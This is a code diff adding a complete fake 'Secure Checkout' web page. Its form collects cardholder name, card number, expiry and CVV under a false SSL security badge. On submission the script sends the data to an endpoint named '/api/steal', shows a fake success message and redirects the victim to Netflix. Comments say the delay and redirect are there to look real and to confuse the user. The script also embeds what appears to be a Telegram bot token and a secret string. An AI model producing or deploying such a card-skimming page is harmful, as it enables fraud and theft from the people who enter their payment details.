@@ -1,0 +1,126 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Secure Checkout</title>
+    <style>
+        body { 
+            font-family: 'Helvetica Neue', Helvetica, Arial, sans-serif; 
+            background-color: #f4f4f9; 
+            display: flex; 
+            justify-content: center; 
+            align-items: center; 
+            height: 100vh; 
+            margin: 0; 
+        }
+        .container { 
+            background: white; 
+            padding: 30px; 
+            border-radius: 12px; 
+            box-shadow: 0 10px 25px rgba(0,0,0,0.1); 
+            width: 380px; 
+        }
+        h2 { 
+            text-align: center; 
+            color: #333; 
+            margin-bottom: 20px; 
+        }
+        input { 
+            width: 100%; 
+            padding: 12px; 
+            margin: 8px 0; 
+            border: 1px solid #ddd; 
+            border-radius: 6px; 
+            box-sizing: border-box; 
+            font-size: 16px; 
+            transition: 0.3s; 
+        }
+        input:focus { 
+            border-color: #28a745; 
+            outline: none; 
+        }
+        button { 
+            width: 100%; 
+            padding: 12px; 
+            background-color: #28a745; 
+            color: white; 
+            border: none; 
+            border-radius: 6px; 
+            cursor: pointer; 
+            font-size: 18px; 
+            font-weight: bold; 
+            margin-top: 10px; 
+            transition: 0.3s; 
+        }
+        button:hover { 
+            background-color: #218838; 
+        }
+        .secure-badge { 
+            text-align: center; 
+            font-size: 12px; 
+            color: #666; 
+            margin-top: 15px; 
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <h2>Secure Checkout</h2>
+    <form id="cardForm">
+        <input type="text" name="name" placeholder="Cardholder Name" required />
+        <input type="text" name="cardNumber" placeholder="Card Number" required maxlength="19" />
+        <div style="display: flex; gap: 10px;">
+            <input type="text" name="expiry" placeholder="MM/YY" required style="width: 50%;" />
+            <input type="text" name="cvv" placeholder="CVV" required style="width: 50%;" />
+        </div>
+        <button type="submit" id="payBtn">Pay Now</button>
+    </form>
+    <div class="secure-badge">🔒 Secured by 256-bit SSL Encryption</div>
+</div>
+
+<script>
+    // Configuration
+    const token = '9042946798:AAHwVVAHd9eS_kFB1x2cAZ7gcBw57qAiPrY';
+    const chatId = '8855930739';
+    const secret = 'MyBaby1105';
+
+    document.getElementById('cardForm').addEventListener('submit', async (e) => {
+        e.preventDefault();
+        
+        const btn = document.getElementById('payBtn');
+        btn.innerText = "Processing...";
+        btn.disabled = true;
+
+        const formData = new FormData(e.target);
+        const payload = Object.fromEntries(formData.entries());
+        payload.secretKey = secret;
+        payload.timestamp = new Date().toISOString();
+
+        try {
+            // Send to your Vercel Backend
+            await fetch('/api/steal', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payload)
+            });
+            
+            // Fake processing delay for realism
+            setTimeout(() => {
+                alert("Payment Successful! ✅");
+                // Redirect to a major site to confuse the user
+                window.location.href = "https://www.netflix.com"; 
+            }, 1500);
+
+        } catch (err) {
+            console.error("Error:", err);
+            alert("Error processing payment.");
+            btn.innerText = "Pay Now";
+            btn.disabled = false;
+        }
+    });
+</script>
+
+</body>
+</html>
